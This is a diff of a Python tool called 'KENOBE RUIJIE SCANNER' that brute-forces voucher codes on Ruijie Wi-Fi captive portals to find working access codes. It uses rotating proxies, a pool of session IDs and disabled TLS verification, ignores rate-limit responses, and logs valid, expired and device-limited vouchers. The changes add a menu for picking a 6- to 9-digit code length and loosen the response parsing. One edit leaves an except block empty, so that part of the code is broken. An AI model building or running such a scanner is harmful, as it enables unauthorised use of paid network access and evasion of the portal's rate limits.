@@ -30,6 +30,7 @@ from rich.table import Table
 from rich.align import Align
 from rich.text import Text
 from rich.box import HEAVY, ROUNDED, DOUBLE
+from rich.prompt import Prompt
 
 urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
 
@@ -298,10 +299,10 @@ class ProxyManager:
 
 
 class VoucherScanner:
-    def __init__(self):
+    def __init__(self, length=6):
         self.mode = "num"
         self.portal_url = ""
-        self.length = 6
+        self.length = length
         
         self.proxy_mgr = ProxyManager()
         self.sid_pool = asyncio.Queue(maxsize=SID_POOL_MAX)
@@ -355,10 +356,9 @@ class VoucherScanner:
         layout = Layout()
         layout.split_column(Layout(name="header", size=6), Layout(name="live", size=3), Layout(name="logs", ratio=1), Layout(name="hits", ratio=1))
         
-        # 🌟 KENOBE LOGO & CYBERPUNK DESIGN
         logo = Text()
         logo.append(" ⚡ K E N O B E ⚡ \n", style="bold yellow on red")
-        logo.append("RUIJIE SCANNER v17.0 - OVERLORD\n", style="bold cyan")
+        logo.append(f"RUIJIE SCANNER v17.0 - {self.length} DIGITS\n", style="bold cyan")
         sub = Text(f"Proxies: {s['proxies']} | SID Pool: {s['sid_pool']} | Workers: {s['workers']}", style="bold green", justify="center")
         
         layout["header"].update(Panel(Align.center(Text.assemble(logo, sub)), border_style="magenta", box=DOUBLE))
@@ -474,8 +474,7 @@ class VoucherScanner:
                                 sign = q.get('sign', [None])[0]
                                 ts = q.get('timestamp', [None])[0]
                     except Exception: 
-                        pass
-                    
+                                  
                 if sid:
                     await self.sid_pool.put((sid, sign, ts, mac, ip))
             except Exception:
@@ -514,64 +513,39 @@ class VoucherScanner:
                     if proxy:
                         async with session.post(url, json=data, headers=headers, proxy=proxy, timeout=TIMEOUT, ssl=False) as r:
                             if r.status == 200:
-                                try:
-                                    j = await r.json()
-                                    code = j.get("result", {}).get("respCode") or j.get("result", {}).get("code") or j.get("success")
-                                    if code in (0, "0", True, "true", "success", "ACK", "1"):
+                                text = await r.text()
+                                low = text.lower()
+                                
+                                if '"success":true' in low or '"authresult":"1"' in low:
+                                    try:
+                                        j = json.loads(text)
                                         tl, raw = parse_remaining_time(j)
-                                        self._record_hit(voucher, "FOUND", tl=tl)
-                                    elif code in (1, "1", "INVALID", "voucher_not_found", 1003, "1003"):
-                                        pass
-                                    elif code in (2, "2", "EXPIRED", "voucher_expired", 1004, "1004"):
-                                        self._record_hit(voucher, "EXPIRED", tl="real")
-                                    elif code in (3, "3", "STA_LIMIT", "device_limit", 1005, "1005"):
-                                        self._record_hit(voucher, "STA_LIMIT", tl="real")
-                                    else:
-                                        text = await r.text()
-                                        low = text.lower()
-                                        if '"success":true' in low or '"authresult":"1"' in low:
-                                            tl, raw = parse_remaining_time(j)
-                                            self._record_hit(voucher, "FOUND", tl=tl)
-                                        elif "voucher_not_found" in low or "invalid" in low:
-                                            pass
-                                        elif "expired" in low:
-                                            self._record_hit(voucher, "EXPIRED", tl="real")
-                                        elif "reach limit" in low or "device limit" in low or "sta_limit" in low:
-                                            self._record_hit(voucher, "STA_LIMIT", tl="real")
-                                except Exception:
-                                    text = await r.text()
-                                    low = text.lower()
-                                    if '"success":true' in low or '"authresult":"1"' in low:
-                                        self._record_hit(voucher, "FOUND")
+                                    except:
+                                        tl = None
+                                    self._record_hit(voucher, "FOUND", tl=tl)
+                                elif "expired" in low:
+                                    self._record_hit(voucher, "EXPIRED", tl="real")
+                                elif "reach limit" in low or "device limit" in low or "sta_limit" in low:
+                                    self._record_hit(voucher, "STA_LIMIT", tl="real")
                             elif r.status in (429, 403):
                                 pass
                     else:
                         async with session.post(url, json=data, headers=headers, timeout=TIMEOUT, ssl=False) as r:
                             if r.status == 200:
-                                try:
-                                    j = await r.json()
-                                    code = j.get("result", {}).get("respCode") or j.get("result", {}).get("code") or j.get("success")
-                                    if code in (0, "0", True, "true", "success", "ACK", "1"):
+                                text = await r.text()
+                                low = text.lower()
+                                
+                                if '"success":true' in low or '"authresult":"1"' in low:
+                                    try:
+                                        j = json.loads(text)
                                         tl, raw = parse_remaining_time(j)
-                                        self._record_hit(voucher, "FOUND", tl=tl)
-                                    elif code in (2, "2", "EXPIRED", "voucher_expired", 1004, "1004"):
-                                        self._record_hit(voucher, "EXPIRED", tl="real")
-                                    elif code in (3, "3", "STA_LIMIT", "device_limit", 1005, "1005"):
-                                        self._record_hit(voucher, "STA_LIMIT", tl="real")
-                                    else:
-                                        text = await r.text()
-                                        low = text.lower()
-                                        if '"success":true' in low or '"authresult":"1"' in low:
-                                            tl, raw = parse_remaining_time(j)
-                                            self._record_hit(voucher, "FOUND", tl=tl)
-                                        elif "expired" in low:
-                                            self._record_hit(voucher, "EXPIRED", tl="real")
-                                        elif "reach limit" in low or "device limit" in low:
-                                            self._record_hit(voucher, "STA_LIMIT", tl="real")
-                                except Exception:
-                                    pass
-                            elif r.status in (429, 403):
-                                pass
+                                    except:
+                                        tl = None
+                                    self._record_hit(voucher, "FOUND", tl=tl)
+                                elif "expired" in low:
+                                    self._record_hit(voucher, "EXPIRED", tl="real")
+                                elif "reach limit" in low or "device limit" in low:
+                                    self._record_hit(voucher, "STA_LIMIT", tl="real")
                 except Exception:
                     pass
 
@@ -622,10 +596,33 @@ class VoucherScanner:
 def main():
     if not check_license():
         return
+        
+    clear_screen()
+    console.print(Panel(Text("⚡ KENOBE SCANNER ⚡", style="bold yellow", justify="center"), border_style="magenta", box=HEAVY))
+    
+    # ဒီနေရာမှာ Length ရွေးခိုင်းပါမယ်
+    console.print("\n[bold cyan]Select Code Length (Number Only):[/bold cyan]")
+    console.print("[green]1.[/green] 6 Digits")
+    console.print("[green]2.[/green] 7 Digits")
+    console.print("[green]3.[/green] 8 Digits")
+    console.print("[green]4.[/green] 9 Digits")
+    console.print("[red]0.[/red] Exit\n")
+    
+    length_choice = Prompt.ask("[yellow]>> Select (0-4)[/yellow]")
+    
+    if length_choice == "0":
+        return
+        
+    length_map = {"1": 6, "2": 7, "3": 8, "4": 9}
+    selected_length = length_map.get(length_choice, 6)
+    
+    console.print(f"\n[bold green][+] Selected: {selected_length} Digits[/bold green]")
     console.print("[bold cyan]Starting Scanner in 3 seconds...[/]")
     time.sleep(3)
     
-    scanner = VoucherScanner()
+    # ရွေးချယ်ထားတဲ့ Length ကို Scanner ဆီ ပို့ပေးလိုက်ပါမယ်
+    scanner = VoucherScanner(length=selected_length)
+    
     try:
         asyncio.run(scanner.run())
     except KeyboardInterrupt:
